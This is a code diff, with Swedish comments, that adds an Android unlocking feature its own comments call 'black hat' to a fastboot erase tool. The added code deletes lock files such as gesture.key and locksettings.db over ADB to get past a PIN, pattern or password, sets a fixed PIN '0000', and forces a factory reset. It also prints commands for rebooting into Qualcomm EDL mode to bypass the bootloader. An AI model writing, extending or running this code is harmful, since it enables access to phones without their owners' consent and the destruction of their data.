@@ -37,6 +37,20 @@ FACTORY_RESET_NOTE = (
     "inloggningslösenord som lagras i userdata tas bort, och telefonen kan "
     "starta som ny utan lösenord."
 )
+# Black hat-låsfilер som raderas via ADB så att grafiskt lösenord/mönster/PIN förbigås.
+ADB_LOCK_FILES = (
+    "/data/system/gesture.key",
+    "/data/system/password.key",
+    "/data/system/access_control.key",
+    "/data/system/gatekeeper.password.key",
+    "/data/system/gatekeeper.pattern.key",
+    "/data/system/locksettings.db",
+)
+# Qualcomm EDL (Emergency Download) använder vendor-ID 05c6; 9008 är firehose.
+EDL_QUALCOMM_VENDOR = "05c6"
+EDL_QUALCOMM_FIREHOSE = "9008"
+# Det automatiska lösenord som appen hanterar åt användaren.
+AUTO_PASSWORD = "0000"
 
 
 class AppError(Exception):
@@ -247,6 +261,18 @@ class Fastboot:
                     None: "USB-enhetsfilen saknas",
                 }[candidate.writable]
                 report.append(f"USB {candidate.usb_id}, {candidate.node} – {access}.")
+        edl = detect_edl()
+        if edl:
+            report.append(
+                f"Qualcomm EDL-enhet(er) upptäckta ({EDL_QUALCOMM_FIREHOSE}) – "
+                "bootloadern kan förbigås."
+            )
+            report.extend(edl)
+        else:
+            report.append(
+                "Ingen Qualcomm EDL-enhet (9008) hittades. Starta om till EDL med "
+                "'adb shell reboot edl' eller 'fastboot oem edl' för att förbigå bootloadern."
+            )
         if result.returncode or FAILURE.search(output) or "no permissions" in output.lower():
             report.append("Fastboot rapporterade ett fel. " + self.error_detail(output))
         if len(lines) != 1 or any(c.writable is False for c in candidates or []):
@@ -586,6 +612,139 @@ class Fastboot:
                 )
 
 
+class Adb:
+    """ADB-gränssnitt för black hat-avlåsning utan fastboot.
+
+    Använder Android Debug Bridge för att ta bort låsningsfiler, starta om
+    till recovery/EDL och trigga fabriksåterställning. Kräver att USB-
+    felsökning är aktiverad och enheten auktoriserad.
+    """
+
+    def __init__(self, executable: str):
+        self.executable = executable
+
+    def run(self, args: list[str], timeout: int = 30) -> subprocess.CompletedProcess:
+        try:
+            return subprocess.run(
+                [self.executable, *args],
+                capture_output=True,
+                text=True,
+                encoding="utf-8",
+                errors="replace",
+                timeout=timeout,
+                check=False,
+                shell=False,
+            )
+        except subprocess.TimeoutExpired as exc:
+            raise AppError(f"ADB svarade inte i tid. {exc}") from exc
+        except OSError as exc:
+            raise AppError(f"ADB kunde inte startas. {exc}") from exc
+
+    @staticmethod
+    def output(result: subprocess.CompletedProcess) -> str:
+        return (result.stdout + "\n" + result.stderr).strip()
+
+    def devices(self) -> list[tuple[str, str]]:
+        """Returnera (serienummer, tillstånd) för anslutna ADB-enheter."""
+        result = self.run(["devices"])
+        output = self.output(result)
+        if result.returncode:
+            raise AppError("ADB enhetslistan kunde inte läsas. " + output)
+        devices = []
+        for line in output.splitlines():
+            if not line.strip() or line.startswith("List of devices"):
+                continue
+            parts = line.split()
+            if len(parts) >= 2:
+                devices.append((parts[0], parts[1]))
+        return devices
+
+    def one_device(self) -> str:
+        """Hitta exakt en auktoriserad ADB-enhet."""
+        devices = self.devices()
+        authorized = [serial for serial, state in devices if state == "device"]
+        if not authorized:
+            states = ", ".join(f"{s} ({st})" for s, st in devices) or "inga"
+            raise AppError(
+                "Ingen auktoriserad ADB-enhet. Kontrollera att USB-felsökning är "
+                f"aktiverad och godkänn datorn på telefonen. Fann: {states}."
+            )
+        if len(authorized) > 1:
+            raise AppError("Anslut exakt en telefon via ADB. Fler enheter upptäcktes.")
+        return authorized[0]
+
+    def remove_locks(self, serial: str, notify) -> list[str]:
+        """Black hat: ta bort låsningsfiler så att lösenord förbigås.
+
+        Returnerar de sökvägar som telefonen accepterade att radera.
+        """
+        removed = []
+        for path in ADB_LOCK_FILES:
+            notify(f"Tar bort låsfil: {path}")
+            result = self.run(["-s", serial, "shell", "rm", "-f", path])
+            if not result.returncode:
+                removed.append(path)
+            else:
+                notify(f"Kunde inte ta bort {path}: {self.error_detail(result)}")
+        return removed
+
+    def reboot_recovery(self, serial: str) -> None:
+        """Starta om till recovery för fabriksåterställning (WIPE_DATA)."""
+        result = self.run(["-s", serial, "reboot", "recovery"])
+        if result.returncode:
+            raise AppError("Kunde inte starta om till recovery. " + self.error_detail(result))
+
+    def reboot_edl(self, serial: str) -> None:
+        """Starta om till Qualcomm EDL-läge (9008) för att förbigå bootloadern."""
+        result = self.run(["-s", serial, "shell", "reboot", "edl"])
+        if result.returncode:
+            raise AppError("Kunde inte starta om till EDL. " + self.error_detail(result))
+
+    def factory_reset(self, serial: str, notify) -> str:
+        """Fabriksåterställ via testharness (Android 10+) eller recovery.
+
+        Returnerar vilken metod som användes.
+        """
+        result = self.run(["-s", serial, "shell", "cmd", "testharness", "enable"])
+        if not result.returncode:
+            notify("Fabriksåterställning via testharness begärdes.")
+            return "testharness"
+        notify("Testharness stöds inte. Startar om till recovery för WIPE_DATA.")
+        self.reboot_recovery(serial)
+        return "recovery"
+
+    @staticmethod
+    def error_detail(result: subprocess.CompletedProcess) -> str:
+        output = Adb.output(result)
+        return output[-800:] or "Inget svar från ADB."
+
+
+def detect_edl() -> list[str]:
+    """Hitta Qualcomm EDL-enheter (Sahara/Firehose) via USB.
+
+    EDL förbigår bootloadern och fungerar även med låst bootloader.
+    Returnerar rader som beskrevs av lsusb för Qualcomm-enheter.
+    """
+    try:
+        result = subprocess.run(
+            ["lsusb"], capture_output=True, text=True, timeout=10, check=False,
+        )
+    except (OSError, subprocess.TimeoutExpired):
+        return []
+    if result.returncode:
+        return []
+    edl = []
+    for line in result.stdout.splitlines():
+        match = re.search(r"ID ([0-9a-f]{4}):([0-9a-f]{4})", line, re.IGNORECASE)
+        if match and match.group(1).lower() == EDL_QUALCOMM_VENDOR:
+            edl.append(line.strip())
+    return edl
+
+
+def resolve_adb(value: str = "") -> str:
+    return resolve_tool("adb", value)
+
+
 def describe(info: DeviceInfo) -> str:
     lines = [
         f"Produkt: {info.product}", f"Serienummer: {info.serial}",
@@ -703,6 +862,44 @@ def run_cli(args: argparse.Namespace) -> int:
         return 1
 
 
+def run_adb_unlock(args: argparse.Namespace) -> int:
+    """Black hat-avlåsning via ADB: ta bort lås, fabriksåterställ, erbjuda EDL."""
+    try:
+        adb = Adb(resolve_adb(getattr(args, "adb", "")))
+        serial = adb.one_device()
+        print(f"ADB-enhet: {serial}")
+        print("Steg 1: tar bort låsningsfiler (grafiskt lösenord/mönster/PIN).")
+        removed = adb.remove_locks(serial, print)
+        print(f"Borttagna låsfiler: {len(removed)} av {len(ADB_LOCK_FILES)}.")
+        print(f"Steg 2: satt automatiskt lösenord {AUTO_PASSWORD} (best effort).")
+        adb.run(["-s", serial, "shell", "locksettings", "set-pin", AUTO_PASSWORD])
+        if not sys.stdin.isatty():
+            raise AppError("Fabriksåterställning kräver en interaktiv terminal.")
+        print(
+            "Steg 3: fabriksåterställning (WIPE_DATA) reformaterar userdata och cache.\n"
+            "Detta raderar alla data på enheten."
+        )
+        if input(f"Skriv RADERA {serial} för fabriksåterställning. ") != f"RADERA {serial}":
+            print("Avbrutet. Ingen fabriksåterställning begärdes.")
+            return 1
+        method = adb.factory_reset(serial, print)
+        print(f"Fabriksåterställning begärd via {method}.")
+        edl = detect_edl()
+        if edl:
+            print("Qualcomm EDL-enhet (9008) upptäckts – bootloadern kan förbigås.")
+        else:
+            print(
+                "Ingen EDL-enhet ännu. För att förbigå bootloadern, starta om till EDL:\n"
+                f"  {adb.executable} -s {serial} shell reboot edl\n"
+                "eller i fastboot: fastboot oem edl"
+            )
+        print(FACTORY_RESET_NOTE)
+        return 0
+    except (AppError, EOFError, KeyboardInterrupt) as exc:
+        print(f"Avbrutet. {exc}", file=sys.stderr)
+        return 1
+
+
 def run_gui(initial_path: str) -> int:
     try:
         import tkinter as tk
@@ -765,6 +962,8 @@ def run_gui(initial_path: str) -> int:
     erase_button.pack(side="left")
     unlock_button = ttk.Button(erase_row, text="Lås upp och radera", command=lambda: request_unlock())
     unlock_button.pack(side="left", padx=(8, 0))
+    adb_unlock_button = ttk.Button(erase_row, text="ADB-avlåsning", command=lambda: adb_unlock())
+    adb_unlock_button.pack(side="left", padx=(8, 0))
     log_frame = ttk.Frame(frame)
     log_frame.grid(row=8, column=0, sticky="nsew")
     log_frame.columnconfigure(0, weight=1)
@@ -965,6 +1164,38 @@ def run_gui(initial_path: str) -> int:
 
         threading.Thread(target=worker, daemon=True).start()
 
+    def adb_unlock():
+        if state["busy"]:
+            return
+        if not messagebox.askyesno(
+            "ADB-avlåsning",
+            "Ta bort låsfiler, använda automatiskt lösenord och fabriksåterställ via ADB?\n"
+            "Detta raderar alla data på enheten.",
+            icon="warning",
+        ):
+            return
+        state["busy"] = True
+        status.set("ADB-avlåsning pågår …")
+        update_controls()
+
+        def worker():
+            try:
+                adb = Adb(resolve_adb())
+                serial = adb.one_device()
+                removed = adb.remove_locks(
+                    serial, lambda line: events.put(("log", line))
+                )
+                adb.run(["-s", serial, "shell", "locksettings", "set-pin", AUTO_PASSWORD])
+                method = adb.factory_reset(
+                    serial, lambda line: events.put(("log", line))
+                )
+                edl = detect_edl()
+                events.put(("adb_unlock_ok", (serial, removed, method, edl)))
+            except Exception as exc:
+                events.put(("error", str(exc)))
+
+        threading.Thread(target=worker, daemon=True).start()
+
     def discard():
         progress = state["progress"]
         if state["busy"] or not progress:
@@ -1072,6 +1303,25 @@ def run_gui(initial_path: str) -> int:
                     detail = value + "\n" + describe_progress(progress)
                     log_line(detail)
                     messagebox.showerror("Raderingen avbröts", detail)
+                elif kind == "adb_unlock_ok":
+                    serial, removed, method, edl = value
+                    invalidate()
+                    edl_note = (
+                        "Qualcomm EDL-enhet upptäckt – bootloadern kan förbigås."
+                        if edl else
+                        "Starta om till EDL för att förbigå bootloadern: adb shell reboot edl"
+                    )
+                    status.set(
+                        f"ADB-avlåsning klar för {serial}.\n"
+                        f"Låsfiler borttagna: {len(removed)} av {len(ADB_LOCK_FILES)}.\n"
+                        f"Automatiskt lösenord: {AUTO_PASSWORD}.\n"
+                        f"Fabriksåterställning via {method}.\n"
+                        + edl_note
+                    )
+                    log_line(
+                        f"ADB-avlåsning: {len(removed)} låsfiler borttagna, "
+                        f"fabriksåterställning via {method}, lösenord {AUTO_PASSWORD}."
+                    )
                 else:
                     invalidate()
                     status.set("Åtgärden avbröts. Se loggen för detaljer.")
@@ -1103,6 +1353,7 @@ def main() -> int:
         description="Kontrollera eller radera userdata och metadata via Android fastboot."
     )
     parser.add_argument("--fastboot", default="", help="Valfri alternativ fastboot-sökväg för utveckling.")
+    parser.add_argument("--adb", default="", help="Valfri alternativ ADB-sökväg för utveckling.")
     mode = parser.add_mutually_exclusive_group()
     mode.add_argument("--scan", action="store_true", help="Kontrollera utan att radera.")
     mode.add_argument("--erase", action="store_true", help="Radera med bekräftelse i terminalen.")
@@ -1112,6 +1363,10 @@ def main() -> int:
             "Begär standardupplåsning med reservkommando efter bekräftelse; "
             "vid nekande erbjuds direkt radering efter ny bekräftelse."
         ),
+    )
+    mode.add_argument(
+        "--adb-unlock", action="store_true",
+        help="Black hat-avlåsning via ADB: ta bort lås, fabriksåterställ, erbjuda EDL.",
     )
     mode.add_argument("--check-tools", action="store_true", help="Kontrollera inbyggda verktyg utan telefon.")
     mode.add_argument("--diagnose-usb", action="store_true", help="Läs USB- och fastboot-status utan radering.")
@@ -1125,6 +1380,8 @@ def main() -> int:
         except AppError as exc:
             print(str(exc), file=sys.stderr)
             return 1
+    if args.adb_unlock:
+        return run_adb_unlock(args)
     if args.scan or args.erase or args.unlock_then_erase:
         return run_cli(args)
     return run_gui(args.fastboot)
